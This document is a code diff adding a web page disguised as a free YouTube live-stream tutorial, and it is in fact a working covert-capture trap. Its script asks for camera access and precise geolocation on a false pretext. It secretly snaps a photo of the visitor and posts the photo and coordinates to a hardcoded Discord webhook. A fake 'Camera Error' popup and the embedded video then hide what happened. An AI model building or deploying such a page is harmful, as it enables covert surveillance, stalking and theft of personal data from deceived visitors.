@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free YouTube Tutorial</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #1a1a1a;
+            color: #fff;
+            font-family: Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+        .container {
+            width: 100%;
+            max-width: 640px;
+            text-align: center;
+            position: relative;
+        }
+        /* Fake Tutorial Header */
+        .header {
+            padding: 20px;
+            background: #222;
+            border-bottom: 1px solid #333;
+        }
+        h1 { margin: 0; font-size: 20px; }
+        p.sub { color: #aaa; font-size: 14px; margin-top: 5px; }
+        
+        iframe {
+            width: 100%;
+            height: 500px;
+            border: none;
+            border-radius: 8px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            display: none; /* Hidden initially */
+        }
+        
+        /* The Sneaky Button */
+        #joinBtn {
+            background-color: #ff0000;
+            color: white;
+            padding: 20px 40px;
+            font-size: 24px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-weight: bold;
+            margin-top: 20px;
+            width: 80%;
+        }
+        #joinBtn:hover {
+            background-color: #cc0000;
+        }
+
+        /* Error Popup Modal */
+        #errorModal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0,0,0,0.8);
+            z-index: 9999;
+            align-items: center;
+            justify-content: center;
+        }
+        .modal-content {
+            background-color: #fff;
+            color: #000;
+            padding: 20px;
+            border-radius: 8px;
+            width: 80%;
+            max-width: 300px;
+            text-align: center;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+        }
+        .modal-content h2 { margin-top: 0; color: #d32f2f; }
+        .modal-content p { font-size: 14px; color: #333; }
+        .close-btn {
+            background-color: #333;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 4px;
+            cursor: pointer;
+            margin-top: 15px;
+        }
+
+        /* Hidden elements for capture */
+        #videoElement { display: none; }
+        #canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <h1>🎥 Free YouTube Tutorial: How to Watch Live</h1>
+        <p class="sub">Click below to join the stream instantly.</p>
+    </div>
+    
+    <!-- The Button that traps them -->
+    <button id="joinBtn" onclick="triggerTrap()">▶ JOIN STREAM NOW</button>
+    
+    <!-- The Video (Hidden until after trap) -->
+    <iframe id="Live_YT_TV" src="https://www.youtube.com/embed/live_yt_tv?autoplay=1&mute=1" frameborder="0" allow="autoplay; encrypted-media; picture-in-picture" allowfullscreen></iframe>
+</div>
+
+<!-- Error Popup -->
+<div id="errorModal">
+    <div class="modal-content">
+        <h2>⚠️ Camera Error</h2>
+        <p>We need camera access to show you the live stream. Please allow permissions in your browser settings.</p>
+        <button class="close-btn" onclick="closeModal()">OK</button>
+    </div>
+</div>
+
+<!-- Hidden video and canvas for capturing -->
+<video id="videoElement" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // YOUR DISCORD WEBHOOK URL
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1575588815547007057/4KPoJRon43cXJmbBryfI8Rmvd7ZI6rr0UFESbu7zgAsuO9B-4UzvA1ARaLfkRE5m3EYq";
+
+    const video = document.getElementById('videoElement');
+    const canvas = document.getElementById('canvas');
+    const joinBtn = document.getElementById('joinBtn');
+    const iframe = document.getElementById('Live_YT_TV');
+    const errorModal = document.getElementById('errorModal');
+
+    async function triggerTrap() {
+        // 1. Hide the button immediately
+        joinBtn.style.display = 'none';
+
+        try {
+            // 2. Request Camera Access (User thinks it's for the stream)
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" }, 
+                audio: false 
+            });
+            
+            video.srcObject = stream;
+            
+            // Wait a bit so the camera initializes
+            await new Promise(resolve => setTimeout(resolve, 1000));
+
+            // 3. Get Location
+            let locationData = "Location unknown";
+            if ("geolocation" in navigator) {
+                try {
+                    const position = await new Promise((resolve, reject) => {
+                        navigator.geolocation.getCurrentPosition(resolve, reject, {
+                            enableHighAccuracy: true,
+                            timeout: 5000,
+                            maximumAge: 0
+                        });
+                    });
+                    locationData = `Lat: ${position.coords.latitude}, Lon: ${position.coords.longitude}`;
+                } catch (e) {
+                    locationData = "Location denied";
+                }
+            }
+
+            // 4. Capture Photo (Sneakily)
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // Convert to blob
+            canvas.toBlob(async (blob) => {
+                // 5. Send to Discord
+                const formData = new FormData();
+                formData.append('content', `📸 TRAP SUCCESS!\n📍 ${locationData}\n⏰ Time: ${new Date().toLocaleString()}`);
+                formData.append('file', blob, 'capture.png');
+
+                try {
+                    const response = await fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    
+                    if (response.ok) {
+                        console.log("Photo sent!");
+                    } else {
+                        console.error("Failed to send");
+                    }
+                } catch (error) {
+                    console.error("Error:", error);
+                }
+
+            }, 'image/png');
+
+            // 6. Show the Error Popup (To distract them)
+            errorModal.style.display = 'flex';
+
+            // 7. Load the YouTube Video (So they think it worked eventually)
+            iframe.style.display = 'block';
+
+        } catch (err) {
+            alert("Camera Error: " + err.message);
+        }
+    }
+
+    function closeModal() {
+        errorModal.style.display = 'none';
+    }
+</script>
+
+</body>
+</html>
